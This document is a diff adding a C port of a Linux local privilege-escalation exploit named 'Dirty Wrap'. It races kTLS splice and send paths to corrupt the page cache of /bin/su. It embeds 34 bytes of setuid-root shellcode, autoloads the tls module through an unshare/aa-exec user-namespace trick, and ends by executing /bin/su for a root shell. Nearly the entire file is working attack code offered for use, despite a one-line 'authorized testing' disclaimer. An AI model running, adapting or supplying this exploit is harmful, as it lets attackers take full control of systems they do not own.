@@ -1,0 +1,238 @@
+// SPDX-License-Identifier: MIT
+// Copyright (c) 2026 Juan Agustin Niccolini <juanagusnicco@gmail.com>
+//
+// Dirty Wrap - a page cache corruption bug in the Linux tls module.
+//
+// C port of DirtyWrap.py. Behaviour is intentionally identical: it overwrites
+// the page-cache pages of /bin/su with attacker chosen bytes by abusing
+// sk_msg_clone()'s copy-cursor handling on the software-kTLS send path. For
+// authorized testing only. Not executed here.
+
+#define _GNU_SOURCE
+#include <errno.h>
+#include <fcntl.h>
+#include <netinet/in.h>
+#include <pthread.h>
+#include <sched.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <sys/socket.h>
+#include <sys/types.h>
+#include <sys/uio.h>
+#include <unistd.h>
+
+// --- Linux socket option / flag constants (pinned, see Python original) -----
+#define SOL_TCP        6
+#define TCP_ULP        31
+#define SOL_TLS        282
+#define TLS_TX         1
+#define MSG_MORE_OURS  0x8000
+#define MSG_DONTWAIT_OURS 0x40
+#define SPLICE_F_MORE  4
+
+// AES-GCM-128 crypto_info, all-zero key: version TLS 1.2, cipher 51, 37 zeros.
+static const unsigned char tls_crypto_info[40] = {
+    0x03, 0x03, 0x33, 0 /* remaining 37 bytes zero-initialized */
+};
+
+// 34-byte x86-64 shellcode: setuid(0); execve("/bin/sh", argv, NULL).
+static const char *PAYLOAD_HEX =
+    "31ff"
+    "6a69" "58"
+    "0f05"
+    "31d2"
+    "52"
+    "48b82f62696e2f736800"
+    "50"
+    "4889e7"
+    "52"
+    "57"
+    "4889e6"
+    "6a3b" "58"
+    "0f05";
+
+#define PAYLOAD_LEN 34
+static unsigned char payload[PAYLOAD_LEN];
+
+#define TARGET "/bin/su"
+
+static void die(const char *msg) {
+    perror(msg);
+    exit(1);
+}
+
+static void decode_hex(const char *hex, unsigned char *out, size_t max) {
+    size_t n = 0;
+    while (*hex && n < max) {
+        unsigned int v;
+        if (sscanf(hex, "%2x", &v) != 1) break;
+        out[n++] = (unsigned char)v;
+        hex += 2;
+    }
+}
+
+// --- shared state with the race-route helper thread -------------------------
+static volatile int step = 0;
+static unsigned char payload_box[16]; // leading 0x90 + up to 15 payload bytes
+static int payload_box_len = 1;
+static int sock_fd;
+static int sp_a_fd, sp_b_fd;
+static int pipe_r, pipe_w;
+static uint64_t entry_off;
+
+static void barrier(void) { __asm__ volatile("" ::: "memory"); }
+
+static void *race_sender(void *arg) {
+    (void)arg;
+    for (;;) {
+        if (step == 1) {
+            // First a single byte (the 0x90 NOP), record held open.
+            if (send(sock_fd, payload_box, 1, MSG_MORE_OURS) < 0) {
+                /* match Python: send errors are ignored here */
+            }
+            barrier();
+            step = 2;
+        } else if (step == 3) {
+            // Then the full (NOP + payload) buffer, record still open.
+            if (send(sock_fd, payload_box, (size_t)payload_box_len, MSG_MORE_OURS) < 0) {
+                /* ignored */
+            }
+            barrier();
+            step = 4;
+        }
+        sched_yield(); // approximates Python's frequent GIL switching
+    }
+    return NULL;
+}
+
+// Index of first payload byte not yet written, or -1 once fully written.
+static int first_wrong_byte(int target) {
+    unsigned char cur[PAYLOAD_LEN];
+    ssize_t got = pread(target, cur, sizeof(cur), (off_t)entry_off);
+    if (got < 0) die("pread");
+    for (size_t i = 0; i < sizeof(cur); i++) {
+        if (i >= (size_t)got || cur[i] != payload[i]) return (int)i;
+    }
+    return -1;
+}
+
+int main(void) {
+    decode_hex(PAYLOAD_HEX, payload, sizeof(payload));
+
+    // --- open the target and locate the code to overwrite -------------------
+    int target = open(TARGET, O_RDONLY);
+    if (target < 0) die("open target");
+
+    unsigned char ebuf[8];
+    if (pread(target, ebuf, 8, 24) != 8) die("pread ELF entry");
+    entry_off = 0;
+    for (int i = 0; i < 8; i++) entry_off |= ((uint64_t)ebuf[i]) << (8 * i);
+
+    // --- kTLS socket: loopback self-connect ---------------------------------
+    sock_fd = socket(AF_INET, SOCK_STREAM, 0);
+    if (sock_fd < 0) die("socket");
+
+    struct sockaddr_in addr;
+    memset(&addr, 0, sizeof(addr));
+    addr.sin_family = AF_INET;
+    addr.sin_addr.s_addr = htonl(INADDR_ANY);
+    addr.sin_port = 0;
+    if (bind(sock_fd, (struct sockaddr *)&addr, sizeof(addr)) < 0) die("bind");
+
+    socklen_t alen = sizeof(addr);
+    if (getsockname(sock_fd, (struct sockaddr *)&addr, &alen) < 0) die("getsockname");
+    if (connect(sock_fd, (struct sockaddr *)&addr, alen) < 0) die("connect");
+
+    // Make tls.ko available (autoload via bonding inside a userns).
+    if (system("aa-exec -p rpm unshare -Urn ip l a x type bond 2>/dev/null || "
+               "unshare -Urn ip l a x type bond 2>/dev/null") != 0) {
+        /* best-effort, just like the Python version */
+    }
+
+    if (setsockopt(sock_fd, SOL_TCP, TCP_ULP, "tls", strlen("tls")) < 0) die("setsockopt TCP_ULP");
+    if (setsockopt(sock_fd, SOL_TLS, TLS_TX, tls_crypto_info, sizeof(tls_crypto_info)) < 0)
+        die("setsockopt TLS_TX");
+
+    // --- plumbing -----------------------------------------------------------
+    int fds[2];
+    if (pipe(fds) < 0) die("pipe");
+    pipe_r = fds[0];
+    pipe_w = fds[1];
+
+    if (socketpair(AF_UNIX, SOCK_STREAM, 0, fds) < 0) die("socketpair");
+    sp_a_fd = fds[0];
+    sp_b_fd = fds[1];
+
+    // One-byte iovec for the race route's vmsplice.
+    static unsigned char gadget_buf[4096];
+    struct iovec gadget_iov = { .iov_base = gadget_buf, .iov_len = 1 };
+
+    pthread_t tid;
+    if (pthread_create(&tid, NULL, race_sender, NULL) != 0) die("pthread_create");
+
+    // --- main overwrite loop ------------------------------------------------
+    int deterministic = 1;
+    int pos = first_wrong_byte(target);
+    unsigned char *recv_buf = malloc(1 << 20);
+    if (!recv_buf) die("malloc");
+
+    while (pos >= 0) {
+        // At most one page's worth, never straddle a page boundary.
+        size_t n = (size_t)(PAYLOAD_LEN - pos);
+        size_t remaining_in_page = 4096 - ((entry_off + pos) % 4096);
+        if (n > remaining_in_page) n = remaining_in_page;
+
+        if (deterministic) {
+            if (lseek(target, (off_t)(entry_off + pos), SEEK_SET) == (off_t)-1) die("lseek");
+            if (splice(target, NULL, pipe_w, NULL, n, 0) < 0) die("splice target");
+            if (splice(pipe_r, NULL, sock_fd, NULL, n, SPLICE_F_MORE) < 0) die("splice to sock");
+            if (send(sp_a_fd, "CCCCCCCCCCCCCCCC", 16, 0) < 0) die("send sp_a");
+            if (splice(sp_b_fd, NULL, pipe_w, NULL, 16, 0) < 0) die("splice sp_b");
+            if (splice(pipe_r, NULL, sock_fd, NULL, 16, SPLICE_F_MORE) < 0) die("splice adj");
+            if (send(sock_fd, payload + pos, n, MSG_MORE_OURS) < 0) die("send payload");
+        } else {
+            if (n > 15) n = 15;
+            size_t filler = 16 - n;
+            payload_box[0] = 0x90;
+            memcpy(payload_box + 1, payload + pos, n);
+            payload_box_len = (int)(1 + n);
+
+            barrier();
+            step = 1;
+            while (step != 2) { barrier(); sched_yield(); }
+
+            if (send(sp_a_fd, "CCCCCCCCCCCCCCCC", filler, 0) < 0) die("send filler");
+            if (lseek(target, (off_t)(entry_off + pos), SEEK_SET) == (off_t)-1) die("lseek race");
+            if (splice(target, NULL, pipe_w, NULL, n, 0) < 0) die("splice target race");
+            if (splice(sp_b_fd, NULL, pipe_w, NULL, filler, 0) < 0) die("splice sp_b race");
+            if (vmsplice(pipe_w, &gadget_iov, 1, 0) < 0) die("vmsplice");
+
+            barrier();
+            step = 3;
+            if (splice(pipe_r, NULL, sock_fd, NULL, n + filler + 1, 0) < 0) die("splice race to sock");
+            while (step != 4) { barrier(); sched_yield(); }
+            step = 0;
+        }
+
+        // Flush the record, then drain without blocking.
+        if (send(sock_fd, "Z", 1, 0) < 0) die("send flush");
+        if (recv(sock_fd, recv_buf, (1 << 20), MSG_DONTWAIT_OURS) < 0) {
+            /* ignored: EAGAIN / nothing readable */
+        }
+
+        // If the deterministic route made no progress, drop to the race route.
+        int nxt = first_wrong_byte(target);
+        if (deterministic && nxt == pos) deterministic = 0;
+        pos = nxt;
+    }
+
+    free(recv_buf);
+    pthread_cancel(tid);
+
+    // /bin/su's page cache now begins with our shellcode; exec it to get root.
+    execl(TARGET, TARGET, (char *)NULL);
+    die("execl");
+    return 1;
+}
